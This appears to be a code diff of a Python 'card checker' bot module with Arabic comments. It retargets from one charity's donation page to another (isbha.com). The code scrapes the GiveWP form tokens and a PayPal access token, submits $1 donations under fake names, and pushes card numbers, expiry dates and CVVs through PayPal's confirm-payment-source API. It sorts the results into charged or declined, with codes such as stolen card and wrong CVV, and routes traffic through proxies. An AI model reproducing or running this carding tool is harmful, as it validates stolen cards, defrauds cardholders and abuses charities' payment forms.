@@ -1,15 +1,14 @@
-"""paypal_engine.py — بوابة PayPal Commerce $1 (scienceforthechurch.org) للبوت.
-نسخة نظيفة من كود PayPal الأصلي، بدون CLI.
+"""paypal_engine.py — بوابة PayPal $1 (isbha.com).
+نسخة نظيفة للبوت من الكود الأصلي.
 ترجع dict موحد: {status, card, message, elapsed, proxy, site}
 """
 import asyncio
 import base64
-import json
-import random
 import re
 import time
 
 import requests
+import urllib3
 
 try:
     from requests_toolbelt.multipart.encoder import MultipartEncoder
@@ -23,26 +22,51 @@ try:
 except ImportError:
     HAS_UA = False
 
-requests.packages.urllib3.disable_warnings()
+urllib3.disable_warnings()
 
-SITE = "scienceforthechurch.org"
-DEV_NAME = "@RootWtad_CK"
+SITE = "isbha.com"
+GATE_NAME = "PayPal Commerce $1"
+
+# خريطة رسائل PayPal → العربية
+PAYPAL_ERRORS = {
+    "DO_NOT_HONOR": "Do not honor",
+    "ACCOUNT_CLOSED": "الحساب مغلق",
+    "PAYER_ACCOUNT_LOCKED_OR_CLOSED": "الحساب مغلق",
+    "LOST_OR_STOLEN": "بطاقة مفقودة/مسروقة",
+    "CVV2_FAILURE": "CVV خاطئ",
+    "SUSPECTED_FRAUD": "اشتباه احتيال",
+    "INVALID_ACCOUNT": "حساب غير صالح",
+    "REATTEMPT_NOT_PERMITTED": "إعادة المحاولة غير مسموحة",
+    "ACCOUNT_BLOCKED_BY_ISSUER": "محظور من البنك",
+    "ORDER_NOT_APPROVED": "الطلب غير معتمد",
+    "PICKUP_CARD_SPECIAL_CONDITIONS": "بطاقة مسحوبة",
+    "PAYER_CANNOT_PAY": "الدافع لا يمكنه الدفع",
+    "INSUFFICIENT_FUNDS": "رصيد غير كافٍ",
+    "GENERIC_DECLINE": "مرفوضة",
+    "COMPLIANCE_VIOLATION": "انتهاك الامتثال",
+    "TRANSACTION_NOT_PERMITTED": "العملية غير مسموحة",
+    "PAYMENT_DENIED": "الدفع مرفوض",
+    "INVALID_TRANSACTION": "عملية غير صالحة",
+    "RESTRICTED_OR_INACTIVE_ACCOUNT": "حساب مقيد/غير نشط",
+    "SECURITY_VIOLATION": "انتهاك أمني",
+    "DECLINED_DUE_TO_UPDATED_ACCOUNT": "مرفوض (حساب محدّث)",
+    "INVALID_OR_RESTRICTED_CARD": "بطاقة غير صالحة",
+    "EXPIRED_CARD": "بطاقة منتهية",
+    "CRYPTOGRAPHIC_FAILURE": "فشل تشفير",
+    "TRANSACTION_CANNOT_BE_COMPLETED": "لا يمكن إكمال العملية",
+    "DECLINED_PLEASE_RETRY": "مرفوض - حاول لاحقاً",
+    "TX_ATTEMPTS_EXCEED_LIMIT": "تجاوز الحد",
+}
 
 
-# ═══════════════════════════════════════════════════════════════
-# مساعدات
-# ═══════════════════════════════════════════════════════════════
 def _gen_ua():
     if HAS_UA:
         try:
             return generate_user_agent()
         except Exception:
             pass
-    return random.choice([
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-        "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-        "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-    ])
+    return ("Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
+            "(KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36")
 
 
 def mask(card):
@@ -87,214 +111,6 @@ def parse_card(raw):
     return {"cc": cc, "mm": mm, "yy": yy, "cvv": cvv}
 
 
-# ═══════════════════════════════════════════════════════════════
-# PayPalCommerce — نفس الكود الأصلي
-# ═══════════════════════════════════════════════════════════════
-class PayPalCommerce:
-    def __init__(self, proxy=None):
-        self.r = requests.Session()
-        self.ua = _gen_ua()
-        self.url = SITE
-        self.proxy = proxy
-        if proxy:
-            self.r.proxies.update(proxy)
-
-    def Key(self):
-        try:
-            headers = {"user-agent": self.ua}
-            response = self.r.get(
-                f"https://{self.url}/donate/",
-                headers=headers,
-                timeout=15,
-                verify=False,
-            )
-            self.id_form1 = re.search(r'name="give-form-id-prefix" value="(.*?)"', response.text).group(1)
-            self.id_form2 = re.search(r'name="give-form-id" value="(.*?)"', response.text).group(1)
-            self.nonec = re.search(r'name="give-form-hash" value="(.*?)"', response.text).group(1)
-            enc = re.search(r'"data-client-token":"(.*?)"', response.text).group(1)
-            dec = base64.b64decode(enc).decode("utf-8")
-            self.au = re.search(r'"accessToken":"(.*?)"', dec).group(1)
-            return True
-        except Exception:
-            return False
-
-    def Krs(self, ccx):
-        ccx = ccx.strip()
-        parts = re.findall(r"\d+", ccx)
-        if len(parts) < 3:
-            return "INVALID_FORMAT"
-        n, mm, yy, cvc = parts[0], parts[1].zfill(2), parts[2], parts[3] if len(parts) > 3 else "000"
-        if len(yy) == 4:
-            yy = yy[2:]
-
-        try:
-            headers = {
-                "origin": f"https://{self.url}",
-                "referer": f"https://{self.url}/donate/",
-                "user-agent": self.ua,
-                "x-requested-with": "XMLHttpRequest",
-            }
-            data = {
-                "give-honeypot": "",
-                "give-form-id-prefix": self.id_form1,
-                "give-form-id": self.id_form2,
-                "give-form-title": "",
-                "give-current-url": f"https://{self.url}/donate/",
-                "give-form-url": f"https://{self.url}/donate/",
-                "give-form-minimum": "1.00",
-                "give-form-maximum": "999999.99",
-                "give-form-hash": self.nonec,
-                "give-price-id": "3",
-                "give-recurring-logged-in-only": "",
-                "give-logged-in-only": "1",
-                "_give_is_donation_recurring": "0",
-                "give_recurring_donation_details": '{"give_recurring_option":"yes_donor"}',
-                "give-amount": "1.00",
-                "give_stripe_payment_method": "",
-                "payment-mode": "paypal-commerce",
-                "give_first": "SKARR",
-                "give_last": "CHECKER",
-                "give_email": "skarr@proton.me",
-                "card_name": "SKARR USER",
-                "card_exp_month": "",
-                "card_exp_year": "",
-                "give_action": "purchase",
-                "give-gateway": "paypal-commerce",
-                "action": "give_process_donation",
-                "give_ajax": "true",
-            }
-            self.r.post(
-                f"https://{self.url}/wp-admin/admin-ajax.php",
-                headers=headers, data=data, timeout=15, verify=False)
-
-            if not HAS_MULTIPART:
-                return "MISSING_DEPENDENCY (requests_toolbelt)"
-
-            data_multipart = MultipartEncoder({
-                "give-honeypot": (None, ""),
-                "give-form-id-prefix": (None, self.id_form1),
-                "give-form-id": (None, self.id_form2),
-                "give-form-title": (None, ""),
-                "give-current-url": (None, f"https://{self.url}/donate/"),
-                "give-form-url": (None, f"https://{self.url}/donate/"),
-                "give-form-minimum": (None, "1.00"),
-                "give-form-maximum": (None, "999999.99"),
-                "give-form-hash": (None, self.nonec),
-                "give-price-id": (None, "3"),
-                "give-recurring-logged-in-only": (None, ""),
-                "give-logged-in-only": (None, "1"),
-                "_give_is_donation_recurring": (None, "0"),
-                "give_recurring_donation_details": (None, '{"give_recurring_option":"yes_donor"}'),
-                "give-amount": (None, "1.00"),
-                "give_stripe_payment_method": (None, ""),
-                "payment-mode": (None, "paypal-commerce"),
-                "give_first": (None, "SKARR"),
-                "give_last": (None, "CHECKER"),
-                "give_email": (None, "skarr@proton.me"),
-                "card_name": (None, "SKARR USER"),
-                "card_exp_month": (None, ""),
-                "card_exp_year": (None, ""),
-                "give-gateway": (None, "paypal-commerce"),
-            })
-            headers["content-type"] = data_multipart.content_type
-            response = self.r.post(
-                f"https://{self.url}/wp-admin/admin-ajax.php",
-                params={"action": "give_paypal_commerce_create_order"},
-                headers=headers, data=data_multipart, timeout=15, verify=False)
-
-            try:
-                tok = response.json()["data"]["id"]
-            except Exception:
-                return "DECLINED (no_order_id)"
-
-            headers_paypal = {
-                "authority": "cors.api.paypal.com",
-                "accept": "*/*",
-                "authorization": f"Bearer {self.au}",
-                "braintree-sdk-version": "3.32.0-payments-sdk-dev",
-                "content-type": "application/json",
-                "origin": "https://assets.braintreegateway.com",
-                "paypal-client-metadata-id": "7d9928a1f3f1fbc240cfd71a3eefe835",
-                "referer": "https://assets.braintreegateway.com/",
-                "user-agent": self.ua,
-            }
-            json_data = {
-                "payment_source": {
-                    "card": {
-                        "number": n,
-                        "expiry": f"20{yy}-{mm}",
-                        "security_code": cvc,
-                        "attributes": {"verification": {"method": "SCA_WHEN_REQUIRED"}},
-                    }
-                },
-                "application_context": {"vault": False},
-            }
-            self.r.post(
-                f"https://cors.api.paypal.com/v2/checkout/orders/{tok}/confirm-payment-source",
-                headers=headers_paypal, json=json_data, timeout=15, verify=False)
-
-            data_approve = MultipartEncoder({
-                "give-honeypot": (None, ""),
-                "give-form-id-prefix": (None, self.id_form1),
-                "give-form-id": (None, self.id_form2),
-                "give-form-title": (None, ""),
-                "give-current-url": (None, f"https://{self.url}/donate/"),
-                "give-form-url": (None, f"https://{self.url}/donate/"),
-                "give-form-minimum": (None, "1.00"),
-                "give-form-maximum": (None, "999999.99"),
-                "give-form-hash": (None, self.nonec),
-                "give-price-id": (None, "3"),
-                "give-recurring-logged-in-only": (None, ""),
-                "give-logged-in-only": (None, "1"),
-                "_give_is_donation_recurring": (None, "0"),
-                "give_recurring_donation_details": (None, '{"give_recurring_option":"yes_donor"}'),
-                "give-amount": (None, "1.00"),
-                "give_stripe_payment_method": (None, ""),
-                "payment-mode": (None, "paypal-commerce"),
-                "give_first": (None, "SKARR"),
-                "give_last": (None, "CHECKER"),
-                "give_email": (None, "skarr@proton.me"),
-                "card_name": (None, "SKARR USER"),
-                "card_exp_month": (None, ""),
-                "card_exp_year": (None, ""),
-                "give-gateway": (None, "paypal-commerce"),
-            })
-            headers["content-type"] = data_approve.content_type
-            response = self.r.post(
-                f"https://{self.url}/wp-admin/admin-ajax.php",
-                params={"action": "give_paypal_commerce_approve_order", "order": tok},
-                headers=headers, data=data_approve, timeout=15, verify=False)
-
-            text = response.text
-            if "true" in text or "sucsess" in text:
-                return "Charge !"
-            elif "INSUFFICIENT_FUNDS" in text or "Insufficient Funds" in text:
-                return "Insufficient Funds"
-            elif "CVV2_FAILURE" in text:
-                return "Card Issuer Declined CVV"
-            else:
-                try:
-                    err_data = response.json().get("data", {}).get("error", {})
-                    if isinstance(err_data, dict) and "details" in err_data:
-                        issue = err_data["details"][0].get("issue", "DECLINED")
-                        return issue
-                    elif isinstance(err_data, str):
-                        try:
-                            parsed = json.loads(err_data)
-                            if "details" in parsed:
-                                return parsed["details"][0].get("issue", "DECLINED")
-                        except Exception:
-                            return err_data
-                    return "DECLINED"
-                except Exception:
-                    return "DECLINED"
-        except Exception as e:
-            return f"CONNECTION_ERROR ({str(e)[:60]})"
-
-
-# ═══════════════════════════════════════════════════════════════
-# PayPalChecker — غلاف async للبوت
-# ═══════════════════════════════════════════════════════════════
 class PayPalChecker:
     """واجهة async موحدة مع engine.ShopifyChecker."""
 
@@ -302,16 +118,16 @@ class PayPalChecker:
         try:
             return await asyncio.wait_for(
                 asyncio.to_thread(self._sync_check, cc, mm, yy, cvv, proxy, log),
-                timeout=150.0
+                timeout=120.0
             )
         except asyncio.TimeoutError:
             return {
                 "status": "ERROR",
                 "card": mask(cc),
-                "message": "انتهت المهلة (150s)",
-                "price": "$1.00",
+                "message": "انتهت المهلة (120s)",
+                "price": None,
                 "order": None,
-                "elapsed": 150,
+                "elapsed": 120,
                 "proxy": proxy or "direct",
                 "site": SITE,
             }
@@ -336,57 +152,258 @@ class PayPalChecker:
                 except Exception:
                     pass
 
-        # تحويل البروكسي إلى dict
-        proxy_dict = None
+        if not HAS_MULTIPART:
+            result["message"] = "مكتبة requests_toolbelt مفقودة"
+            result["elapsed"] = int(time.time() - t0)
+            return result
+
+        if len(yy) == 2:
+            yy_short = yy
+        else:
+            yy_short = yy[2:] if yy.startswith("20") else yy[-2:]
+
+        user = _gen_ua()
+        r = requests.Session()
+        r.verify = False
         if proxy:
             if proxy.startswith("http://") or proxy.startswith("https://"):
-                proxy_dict = {"http": proxy, "https": proxy}
-            elif "@" in proxy:
-                proxy_dict = {"http": f"http://{proxy}", "https": f"http://{proxy}"}
+                r.proxies = {"http": proxy, "https": proxy}
             elif proxy.count(":") == 3:
-                ip, port, user, pwd = proxy.split(":")
-                p = f"http://{user}:{pwd}@{ip}:{port}"
-                proxy_dict = {"http": p, "https": p}
+                ip, port, u, p = proxy.split(":")
+                purl = f"http://{u}:{p}@{ip}:{port}"
+                r.proxies = {"http": purl, "https": purl}
             else:
-                proxy_dict = {"http": f"http://{proxy}", "https": f"http://{proxy}"}
-
-        card_str = f"{cc}|{mm}|{yy}|{cvv}"
+                r.proxies = {"http": f"http://{proxy}", "https": f"http://{proxy}"}
 
         try:
-            gate = PayPalCommerce(proxy_dict)
-            if not gate.Key():
-                result["message"] = "فشل جلب المفاتيح (الموقع محظور أو تغيّر)"
+            # 1) صفحة التبرع
+            headers = {"user-agent": user}
+            resp = r.get(f"https://{SITE}/donations/support-isbha/",
+                         cookies=r.cookies, headers=headers,
+                         timeout=20, verify=False)
+
+            try:
+                id_form1 = re.search(
+                    r'name="give-form-id-prefix" value="(.*?)"', resp.text).group(1)
+                id_form2 = re.search(
+                    r'name="give-form-id" value="(.*?)"', resp.text).group(1)
+                nonec = re.search(
+                    r'name="give-form-hash" value="(.*?)"', resp.text).group(1)
+                enc = re.search(r'"data-client-token":"(.*?)"', resp.text).group(1)
+            except AttributeError:
+                result["message"] = "فشل استخراج tokens من الصفحة"
                 result["elapsed"] = int(time.time() - t0)
                 return result
 
-            res = gate.Krs(card_str)
-            _log(f"PayPal result: {res}")
+            try:
+                dec = base64.b64decode(enc).decode("utf-8")
+                au = re.search(r'"accessToken":"(.*?)"', dec).group(1)
+            except Exception:
+                result["message"] = "فشل فك access token"
+                result["elapsed"] = int(time.time() - t0)
+                return result
+            _log(f"isbha form ready")
 
-            # تصنيف
-            res_lower = (res or "").lower()
-            if "charge" in res_lower or "success" in res_lower:
+            # 2) give_process_donation
+            headers = {
+                "origin": f"https://{SITE}",
+                "referer": f"https://{SITE}/donations/support-isbha/",
+                "user-agent": user,
+                "x-requested-with": "XMLHttpRequest",
+            }
+            data = {
+                "give-honeypot": "",
+                "give-form-id-prefix": id_form1,
+                "give-form-id": id_form2,
+                "give-form-title": "",
+                "give-current-url": f"https://{SITE}/donations/support-isbha/",
+                "give-form-url": f"https://{SITE}/donations/support-isbha/",
+                "give-form-minimum": "1.00",
+                "give-form-maximum": "999999.99",
+                "give-form-hash": nonec,
+                "give-price-id": "3",
+                "give-recurring-logged-in-only": "",
+                "give-logged-in-only": "1",
+                "_give_is_donation_recurring": "0",
+                "give_recurring_donation_details": '{"give_recurring_option":"yes_donor"}',
+                "give-amount": "1.00",
+                "give_stripe_payment_method": "",
+                "payment-mode": "paypal-commerce",
+                "give_first": "John",
+                "give_last": "Doe",
+                "give_email": "john@doe.com",
+                "card_name": "John Doe",
+                "card_exp_month": "",
+                "card_exp_year": "",
+                "give_action": "purchase",
+                "give-gateway": "paypal-commerce",
+                "action": "give_process_donation",
+                "give_ajax": "true",
+            }
+            r.post(f"https://{SITE}/wp-admin/admin-ajax.php",
+                   cookies=r.cookies, headers=headers, data=data,
+                   timeout=20, verify=False)
+
+            # 3) give_paypal_commerce_create_order
+            mp_data = MultipartEncoder({
+                "give-honeypot": (None, ""),
+                "give-form-id-prefix": (None, id_form1),
+                "give-form-id": (None, id_form2),
+                "give-form-title": (None, ""),
+                "give-current-url": (None, f"https://{SITE}/donations/support-isbha/"),
+                "give-form-url": (None, f"https://{SITE}/donations/support-isbha/"),
+                "give-form-minimum": (None, "1.00"),
+                "give-form-maximum": (None, "999999.99"),
+                "give-form-hash": (None, nonec),
+                "give-price-id": (None, "3"),
+                "give-recurring-logged-in-only": (None, ""),
+                "give-logged-in-only": (None, "1"),
+                "_give_is_donation_recurring": (None, "0"),
+                "give_recurring_donation_details": (None, '{"give_recurring_option":"yes_donor"}'),
+                "give-amount": (None, "1.00"),
+                "give_stripe_payment_method": (None, ""),
+                "payment-mode": (None, "paypal-commerce"),
+                "give_first": (None, "John"),
+                "give_last": (None, "Doe"),
+                "give_email": (None, "john@doe.com"),
+                "card_name": (None, "John Doe"),
+                "card_exp_month": (None, ""),
+                "card_exp_year": (None, ""),
+                "give-gateway": (None, "paypal-commerce"),
+            })
+            headers = {
+                "content-type": mp_data.content_type,
+                "origin": f"https://{SITE}",
+                "referer": f"https://{SITE}/donations/support-isbha/",
+                "user-agent": user,
+            }
+            r_create = r.post(
+                f"https://{SITE}/wp-admin/admin-ajax.php",
+                params={"action": "give_paypal_commerce_create_order"},
+                cookies=r.cookies, headers=headers, data=mp_data,
+                timeout=20, verify=False)
+
+            try:
+                tok = r_create.json()["data"]["id"]
+            except (KeyError, ValueError):
+                result["message"] = "فشل إنشاء PayPal order"
+                result["elapsed"] = int(time.time() - t0)
+                return result
+            _log(f"pp order: {tok}")
+
+            # 4) PayPal confirm-payment-source
+            headers = {
+                "authority": "cors.api.paypal.com",
+                "accept": "*/*",
+                "authorization": f"Bearer {au}",
+                "braintree-sdk-version": "3.32.0-payments-sdk-dev",
+                "content-type": "application/json",
+                "origin": "https://assets.braintreegateway.com",
+                "paypal-client-metadata-id": "7d9928a1f3f1fbc240cfd71a3eefe835",
+                "referer": "https://assets.braintreegateway.com/",
+                "user-agent": user,
+            }
+            json_data = {
+                "payment_source": {
+                    "card": {
+                        "number": cc,
+                        "expiry": f"20{yy_short}-{mm}",
+                        "security_code": cvv,
+                        "attributes": {
+                            "verification": {"method": "SCA_WHEN_REQUIRED"},
+                        },
+                    },
+                },
+                "application_context": {"vault": False},
+            }
+            r.post(
+                f"https://cors.api.paypal.com/v2/checkout/orders/{tok}/confirm-payment-source",
+                headers=headers, json=json_data,
+                timeout=30, verify=False)
+
+            # 5) give_paypal_commerce_approve_order
+            mp_data2 = MultipartEncoder({
+                "give-honeypot": (None, ""),
+                "give-form-id-prefix": (None, id_form1),
+                "give-form-id": (None, id_form2),
+                "give-form-title": (None, ""),
+                "give-current-url": (None, f"https://{SITE}/donations/support-isbha/"),
+                "give-form-url": (None, f"https://{SITE}/donations/support-isbha/"),
+                "give-form-minimum": (None, "1.00"),
+                "give-form-maximum": (None, "999999.99"),
+                "give-form-hash": (None, nonec),
+                "give-price-id": (None, "3"),
+                "give-recurring-logged-in-only": (None, ""),
+                "give-logged-in-only": (None, "1"),
+                "_give_is_donation_recurring": (None, "0"),
+                "give_recurring_donation_details": (None, '{"give_recurring_option":"yes_donor"}'),
+                "give-amount": (None, "1.00"),
+                "give_stripe_payment_method": (None, ""),
+                "payment-mode": (None, "paypal-commerce"),
+                "give_first": (None, "John"),
+                "give_last": (None, "Doe"),
+                "give_email": (None, "john@doe.com"),
+                "card_name": (None, "John Doe"),
+                "card_exp_month": (None, ""),
+                "card_exp_year": (None, ""),
+                "give-gateway": (None, "paypal-commerce"),
+            })
+            headers = {
+                "content-type": mp_data2.content_type,
+                "origin": f"https://{SITE}",
+                "referer": f"https://{SITE}/donations/support-isbha/",
+                "user-agent": user,
+            }
+            r_approve = r.post(
+                f"https://{SITE}/wp-admin/admin-ajax.php",
+                params={"action": "give_paypal_commerce_approve_order", "order": tok},
+                cookies=r.cookies, headers=headers, data=mp_data2,
+                timeout=20, verify=False)
+
+            text = r_approve.text or ""
+            _log(f"approve: {text[:300]}")
+
+            # 6) تصنيف النتيجة
+            lower = text.lower()
+
+            if "true" in lower or "success" in lower:
                 result["status"] = "CHARGED"
-                result["message"] = "تم الشحن $1"
-            elif "insufficient" in res_lower:
-                result["status"] = "DECLINED"
-                result["message"] = "رصيد غير كافٍ"
-            elif "cvv" in res_lower:
-                result["status"] = "DECLINED"
-                result["message"] = "CVV خاطئ"
-            elif "connection_error" in res_lower or "timeout" in res_lower:
-                result["status"] = "ERROR"
-                result["message"] = res
-            elif "missing_dependency" in res_lower:
-                result["status"] = "ERROR"
-                result["message"] = "مكتبة requests_toolbelt مفقودة"
-            else:
-                result["status"] = "DECLINED"
-                result["message"] = res or "مرفوضة"
+                result["message"] = "Charge !"
+                result["order"] = tok
+                result["elapsed"] = int(time.time() - t0)
+                return result
 
+            # تحقق من كل كود خطأ
+            for code, ar in PAYPAL_ERRORS.items():
+                if code in text:
+                    result["status"] = "DECLINED"
+                    result["message"] = ar
+                    result["elapsed"] = int(time.time() - t0)
+                    return result
+
+            # fallback: error من JSON
+            try:
+                err = r_approve.json()["data"]["error"]
+                result["status"] = "DECLINED"
+                result["message"] = str(err)[:80]
+                result["elapsed"] = int(time.time() - t0)
+                return result
+            except Exception:
+                pass
+
+            result["status"] = "DECLINED"
+            result["message"] = "UNKNOWN_ERROR"
             result["elapsed"] = int(time.time() - t0)
             return result
 
+        except requests.Timeout:
+            result["message"] = "مهلة"
+        except requests.ConnectionError:
+            result["message"] = "فشل الاتصال"
+        except requests.ProxyError:
+            result["message"] = "خطأ بروكسي"
         except Exception as e:
-            result["message"] = f"خطأ: {type(e).__name__}: {str(e)[:80]}"
-            result["elapsed"] = int(time.time() - t0)
-            return result
+            result["message"] = f"خطأ: {type(e).__name__}"
+
+        result["elapsed"] = int(time.time() - t0)
+        return result
